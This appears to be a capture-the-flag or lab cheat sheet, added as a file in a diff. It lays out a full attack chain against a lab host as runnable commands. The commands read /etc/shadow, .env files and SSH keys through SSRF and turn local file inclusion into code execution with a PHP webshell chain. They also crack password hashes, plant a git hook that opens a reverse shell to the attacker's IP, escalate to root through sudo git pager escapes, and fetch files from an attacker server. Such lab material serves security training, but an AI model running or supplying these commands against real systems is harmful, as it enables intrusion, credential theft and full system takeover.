@@ -1,0 +1,363 @@
+================================================================================
+  CHAINED EXPLOITATION LAB — STEP-BY-STEP COMMANDS
+  Target: 192.168.71.117   (Ports: 22/SSH, 80/HTTP, 5000/Web)
+  Attacker: 10.13.71.50
+================================================================================
+
+
+================================================================================
+STEP 1 — SERVICE ENUMERATION
+================================================================================
+
+# Detailed scan on discovered ports
+nmap -sC -sV -p 22,80,5000 192.168.71.117
+
+# Check port 80
+curl -s http://192.168.71.117/ | head -100
+
+# Check port 5000 (likely Flask/Node app)
+curl -s http://192.168.71.117:5000/ | head -100
+
+# Directory brute-force on port 80
+gobuster dir -u http://192.168.71.117 -w /usr/share/wordlists/dirb/common.txt -x php,html,txt
+
+# Directory brute-force on port 5000
+gobuster dir -u http://192.168.71.117:5000 -w /usr/share/wordlists/dirb/common.txt -x php,html,txt,py
+
+# Check for common files
+curl -s http://192.168.71.117/robots.txt
+curl -s http://192.168.71.117:5000/robots.txt
+
+# Check response headers
+curl -I http://192.168.71.117/
+curl -I http://192.168.71.117:5000/
+
+
+================================================================================
+STEP 2 — SSRF VIA authURL PARAMETER
+================================================================================
+
+# Based on lab description, look for authURL parameter
+# Likely on port 80 or 5000 — test both
+
+# Test on port 80
+curl -v "http://192.168.71.117/login?authURL=http://127.0.0.1:5000/"
+curl -v "http://192.168.71.117/auth?authURL=http://127.0.0.1:5000/"
+curl -v "http://192.168.71.117/callback?authURL=http://127.0.0.1:5000/"
+
+# Test on port 5000
+curl -v "http://192.168.71.117:5000/login?authURL=http://127.0.0.1/"
+curl -v "http://192.168.71.117:5000/auth?authURL=http://127.0.0.1/"
+
+# Once you find the vulnerable endpoint, use SSRF to read files:
+# (replace <VULN_ENDPOINT> with the actual endpoint you found)
+curl "http://192.168.71.117/<VULN_ENDPOINT>?authURL=file:///etc/passwd"
+curl "http://192.168.71.117/<VULN_ENDPOINT>?authURL=file:///etc/shadow"
+
+# Enumerate users from /etc/passwd (look for bash shells)
+curl -s "http://192.168.71.117/<VULN_ENDPOINT>?authURL=file:///etc/passwd" | grep bash
+
+# Read application config files
+curl "http://192.168.71.117/<VULN_ENDPOINT>?authURL=file:///var/www/html/config.php"
+curl "http://192.168.71.117/<VULN_ENDPOINT>?authURL=file:///var/www/html/.env"
+curl "http://192.168.71.117/<VULN_ENDPOINT>?authURL=file:///opt/app/.env"
+curl "http://192.168.71.117/<VULN_ENDPOINT>?authURL=file:///opt/app/config.py"
+
+# Read SSH credentials/keys
+curl "http://192.168.71.117/<VULN_ENDPOINT>?authURL=file:///home/<user>/.ssh/id_rsa"
+
+# Use SSRF to access internal port 5000 (or port 80) from inside
+curl "http://192.168.71.117/<VULN_ENDPOINT>?authURL=http://127.0.0.1:5000/"
+curl "http://192.168.71.117/<VULN_ENDPOINT>?authURL=http://127.0.0.1:8080/"
+curl "http://192.168.71.117/<VULN_ENDPOINT>?authURL=http://127.0.0.1:3306/"
+
+
+================================================================================
+STEP 3 — SSH WITH EXTRACTED CREDENTIALS
+================================================================================
+
+# Use credentials obtained from SSRF
+ssh <username>@192.168.71.117
+
+# If SSH key was found:
+echo "<key_content>" > found_key
+chmod 600 found_key
+ssh -i found_key <username>@192.168.71.117
+
+# Post-login enumeration
+id && whoami
+sudo -l
+cat /etc/passwd | grep bash
+ls -la /home/
+ls -la ~/
+cat ~/.bash_history
+env
+ss -tlnp
+ps aux
+
+
+================================================================================
+STEP 4 — INTERNAL WEB SERVICE + LFI (PHP FILTER)
+================================================================================
+
+# After SSH, check internal services
+ss -tlnp
+
+# The port 5000 service or another internal-only service likely has LFI
+# Look for PHP files with include/require
+find /var/www -name "*.php" 2>/dev/null
+find /opt -name "*.php" 2>/dev/null
+ls -la /var/www/html/
+ls -la /var/www/internal/
+
+# Test LFI on internal service (e.g. reserve.php)
+curl "http://127.0.0.1:5000/reserve.php?reservation=/etc/passwd"
+curl "http://127.0.0.1:5000/reserve.php?reservation=../../../etc/passwd"
+curl "http://127.0.0.1:80/reserve.php?reservation=/etc/passwd"
+
+# PHP filter — read config file as base64
+curl "http://127.0.0.1:<PORT>/reserve.php?reservation=php://filter/convert.base64-encode/resource=config.php"
+curl "http://127.0.0.1:<PORT>/reserve.php?reservation=php://filter/convert.base64-encode/resource=db.php"
+curl "http://127.0.0.1:<PORT>/reserve.php?reservation=php://filter/convert.base64-encode/resource=index.php"
+
+# Decode result
+echo "<base64_output_here>" | base64 -d
+
+# If you need RCE via PHP filter chain, use the generator tool:
+# https://github.com/synacktiv/php_filter_chain_generator
+# python3 php_filter_chain_generator.py --chain '<?php system($_GET["cmd"]); ?>'
+#
+# Then:
+# curl "http://127.0.0.1:<PORT>/reserve.php?reservation=<GENERATED_CHAIN>&cmd=id"
+# curl "http://127.0.0.1:<PORT>/reserve.php?reservation=<GENERATED_CHAIN>&cmd=cat+/etc/shadow"
+
+
+================================================================================
+STEP 5 — EXTRACT DB CREDENTIALS + DUMP HASHES
+================================================================================
+
+# From the config file you read via LFI, get DB creds
+# Common patterns:
+#   $db_host = 'localhost';
+#   $db_user = 'admin';
+#   $db_pass = 'secretpassword';
+#   $db_name = 'webapp';
+
+# Connect to database
+mysql -u <db_user> -p'<db_password>' -h 127.0.0.1 <db_name>
+
+# Or if PostgreSQL:
+PGPASSWORD='<db_password>' psql -h 127.0.0.1 -U <db_user> -d <db_name>
+
+# MySQL commands:
+SHOW DATABASES;
+USE <db_name>;
+SHOW TABLES;
+SELECT * FROM users;
+SELECT username, password FROM users;
+
+# Copy bcrypt hashes for cracking
+# Format: $2y$10$... or $2b$12$...
+
+
+================================================================================
+STEP 6 — CRACK BCRYPT HASHES
+================================================================================
+
+# Save hash to file (on Kali)
+echo '<username>:$2y$10$<full_hash_here>' > hashes.txt
+
+# Or just the hash:
+echo '$2y$10$<full_hash_here>' > hash.txt
+
+# Hashcat — bcrypt = mode 3200
+hashcat -m 3200 hash.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule -o cracked.txt
+
+# John the Ripper alternative (often faster for bcrypt)
+john --wordlist=/usr/share/wordlists/rockyou.txt --rules=best64 hash.txt
+
+# Check results
+hashcat -m 3200 hash.txt --show
+john --show hash.txt
+
+# NOTE: bcrypt is slow to crack, be patient
+# If rule-based attack with best64 doesn't work, try:
+john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt
+hashcat -m 3200 hash.txt /usr/share/wordlists/rockyou.txt
+
+
+================================================================================
+STEP 7 — LATERAL MOVEMENT (SSH AS NEW USER)
+================================================================================
+
+# SSH with cracked password
+ssh <new_user>@192.168.71.117
+
+# Or su locally if already on box
+su - <new_user>
+
+# Enumerate
+id
+sudo -l
+ls -la ~/
+cat ~/.bash_history
+find / -user <new_user> -type f 2>/dev/null
+find / -name ".git" -type d 2>/dev/null
+crontab -l
+
+
+================================================================================
+STEP 8 — GIT POST-MERGE HOOK → ESCALATE TO ANOTHER USER
+================================================================================
+
+# Find Git repos
+find / -name ".git" -type d 2>/dev/null
+
+# Check the repo
+cd /path/to/repo
+ls -la .git/hooks/
+git log --oneline -5
+git remote -v
+
+# Check hook permissions — can you write to them?
+ls -la .git/hooks/
+
+# Create malicious post-merge hook
+cat > .git/hooks/post-merge << 'HOOKEOF'
+#!/bin/bash
+cp /bin/bash /tmp/pwned
+chmod u+s /tmp/pwned
+HOOKEOF
+chmod +x .git/hooks/post-merge
+
+# Alternative: reverse shell in hook
+cat > .git/hooks/post-merge << 'HOOKEOF'
+#!/bin/bash
+bash -i >& /dev/tcp/10.13.71.50/7777 0>&1
+HOOKEOF
+chmod +x .git/hooks/post-merge
+
+# Trigger the hook — needs a merge to happen
+# If there's a cron doing git pull, just wait
+# Or if you can trigger it:
+cd /path/to/repo
+git pull
+
+# If using reverse shell, set up listener first:
+# (on Kali)
+nc -lvnp 7777
+
+# If using SUID bash:
+/tmp/pwned -p
+id
+
+
+================================================================================
+STEP 9 — SUDO GIT → ROOT
+================================================================================
+
+# Check sudo as the new user
+sudo -l
+
+# If you see: (root) NOPASSWD: /usr/bin/git ...
+
+# --- OPTION A: git help → pager escape ---
+sudo git help config
+# In the pager, type:
+!/bin/bash
+
+# --- OPTION B: git log → pager escape ---
+sudo git log
+# Type:
+!/bin/sh
+
+# --- OPTION C: git diff → pager escape ---
+sudo git diff
+# Type:
+!/bin/sh
+
+# --- OPTION D: git branch → pager escape ---
+sudo git branch -a
+# If output is long enough for pager:
+!/bin/sh
+
+# --- OPTION E: Pre-commit hook ---
+cd /tmp && mkdir gitroot && cd gitroot
+git init
+echo test > file.txt
+git add file.txt
+
+cat > .git/hooks/pre-commit << 'HOOKEOF'
+#!/bin/bash
+bash
+HOOKEOF
+chmod +x .git/hooks/pre-commit
+
+sudo git commit -m "pwn"
+
+# --- OPTION F: Post-merge hook ---
+cd /tmp && mkdir gitroot && cd gitroot
+git init
+echo a > file.txt && git add . && git commit -m "a"
+git checkout -b other
+echo b > file.txt && git add . && git commit -m "b"
+git checkout master
+
+cat > .git/hooks/post-merge << 'HOOKEOF'
+#!/bin/bash
+bash
+HOOKEOF
+chmod +x .git/hooks/post-merge
+
+sudo git merge other
+
+# --- OPTION G: GIT_PAGER ---
+sudo GIT_PAGER='/bin/bash' git log
+
+# --- OPTION H: git config core.pager ---
+sudo git -c core.pager='/bin/bash' log
+
+
+================================================================================
+STEP 10 — FLAGS
+================================================================================
+
+# As root:
+whoami && id && hostname && ip addr
+cat /root/flag.txt
+cat /root/proof.txt
+cat /root/root.txt
+find / -name "flag*" -o -name "proof*" 2>/dev/null
+
+# Check for user flags too
+find /home -name "flag*" -o -name "user.txt" -o -name "local.txt" 2>/dev/null
+
+
+================================================================================
+QUICK REFERENCE — USEFUL COMMANDS
+================================================================================
+
+# Port forward (access internal services from Kali)
+ssh -L 5000:127.0.0.1:5000 <user>@192.168.71.117
+
+# Stabilize reverse shell
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+# Ctrl+Z
+stty raw -echo; fg
+export TERM=xterm
+
+# Transfer files to target
+# On Kali:
+python3 -m http.server 8888
+# On target:
+wget http://10.13.71.50:8888/file
+curl http://10.13.71.50:8888/file -o file
+
+# php_filter_chain_generator (for LFI → RCE)
+git clone https://github.com/synacktiv/php_filter_chain_generator
+python3 php_filter_chain_generator.py --chain '<?php system($_GET["cmd"]); ?>'
+
+# LinPEAS (privilege escalation enumeration)
+# On Kali: wget https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh
+# Transfer to target and run:
+chmod +x linpeas.sh && ./linpeas.sh
